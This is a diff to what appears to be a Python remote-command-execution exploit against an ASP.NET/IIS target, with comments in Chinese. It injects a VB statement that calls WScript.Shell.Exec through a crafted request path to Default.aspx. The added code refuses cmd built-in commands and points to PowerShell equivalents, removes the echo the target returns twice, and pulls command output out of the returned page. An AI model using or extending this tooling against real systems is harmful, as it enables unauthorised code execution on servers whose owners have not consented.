@@ -30,6 +30,20 @@ LQ, RQ = "\u201c", "\u201d"
 
 MIN_LEN, MAX_LEN = 259, 295
 
+# cmd 内置命令不是可执行文件，WScript.Shell.Exec 启动不了。
+# 试过在 VB 层用 "cmd" & Chr(47) & "c dir" 包装，但 & 会破坏注入段的文件名
+# 结构，HTTP.sys 直接 400，所以只能在调用前拦下来讲清楚。
+CMD_BUILTINS = {
+    "dir", "ver", "set", "type", "copy", "del", "erase", "md", "mkdir", "rd", "rmdir",
+    "cd", "chdir", "echo", "cls", "title", "vol", "path", "ren", "rename", "move",
+    "attrib", "date", "time", "break", "prompt", "call", "assoc", "ftype", "pushd", "popd",
+}
+
+
+def is_builtin(cmd):
+    return cmd.split(" ", 1)[0].strip().lower() in CMD_BUILTINS
+
+
 def build_code(cmd):
     """生成执行 cmd 并输出 stdout 的单条 VB 语句（不做任何额外拼接）。"""
     if "/" in cmd:
@@ -60,6 +74,75 @@ def strip_tags(text):
     text = re.sub(r"<[^>]+>", "", text)
     return text
 
+def _normalize_map(text):
+    """把连续空白压成单个空格，返回归一化串与每个字符对应的原文下标。"""
+    out, idx_map = [], []
+    prev_space = False
+    for i, ch in enumerate(text):
+        if ch.isspace():
+            if not prev_space:
+                out.append(" ")
+                idx_map.append(i)
+            prev_space = True
+        else:
+            out.append(ch)
+            idx_map.append(i)
+            prev_space = False
+    return "".join(out), idx_map
+
+
+def _find_repeat_cut(norm):
+    """用开头特征串的第二次出现定位第二份的起点。
+
+    不能用"两半是否相等"判断：systeminfo 这类命令的可用内存、运行时长
+    每次都会变，两份内容本来就不一致，只能靠位置特征切。
+    """
+    key = norm[:24]
+    if len(key) < 8:
+        return None
+    start = len(key)
+    while True:
+        pos = norm.find(key, start)
+        if pos < 0:
+            return None
+        rest = len(norm) - pos
+        # 第二份的长度应与第一份在同一量级，否则是内部偶然重复
+        if pos * 0.6 <= rest <= pos * 1.6:
+            return pos
+        start = pos + 1
+
+
+def dedup_output(text):
+    """目标端会把注入代码渲染两次，回显成两份。"""
+    t = text.strip("\r\n")
+    if not t:
+        return t
+
+    lines = [ln for ln in t.splitlines() if ln.strip()]
+    half = len(lines) // 2
+    if half and lines[:half] == lines[half:]:
+        return "\n".join(lines[:half])
+
+    norm, idx_map = _normalize_map(t)
+    norm = norm.strip()
+    if len(norm) < 40:
+        return t
+
+    cut = _find_repeat_cut(norm)
+    if cut:
+        return t[:idx_map[cut]].rstrip("\r\n")
+
+    n = len(norm)
+    mid = n // 2
+    for delta in range(0, mid):
+        for pos in (mid - delta, mid + delta):
+            if pos <= 0 or pos >= n:
+                continue
+            if norm[:pos].rstrip() == norm[pos:].lstrip():
+                return t[:idx_map[pos]].rstrip("\r\n")
+    return t
+
+
 def split_output(body, baseline):
     """命令回显在正文最前面，页面自身内容以基线开头，据此切出回显。"""
     probe_text = strip_tags(baseline).strip()
@@ -69,12 +152,9 @@ def split_output(body, baseline):
     idx = body.find(key)
     if idx <= 0:
         return None
-    head = strip_tags(body[:idx]).strip()
-    lines = [ln for ln in head.splitlines() if ln.strip()]
-    half = len(lines) // 2
-    if half and lines[:half] == lines[half:]:
-        lines = lines[:half]
-    return "\n".join(lines) or None
+    head = strip_tags(body[:idx])
+    out = dedup_output(head).strip()
+    return out or None
 
 def execute(target, cmd, page="Default.aspx", timeout=25.0):
     """在目标上执行一条命令。
@@ -83,6 +163,10 @@ def execute(target, cmd, page="Default.aspx", timeout=25.0):
     便于上层把"打到哪条路径、什么状态"原样呈现给用户。
     """
     meta = {"page": page, "path": "", "code": 0}
+    if is_builtin(cmd):
+        return (False, "「%s」是 cmd 内置命令，WScript.Shell.Exec 只能启动可执行文件，"
+                "执行它会返回 HTTP 500。改用 exe 形式，例如以 powershell 执行 Get-ChildItem 代替 dir。"
+                % cmd.split(" ", 1)[0], meta)
     try:
         code = build_code(cmd)
         path = build_path(code, page)
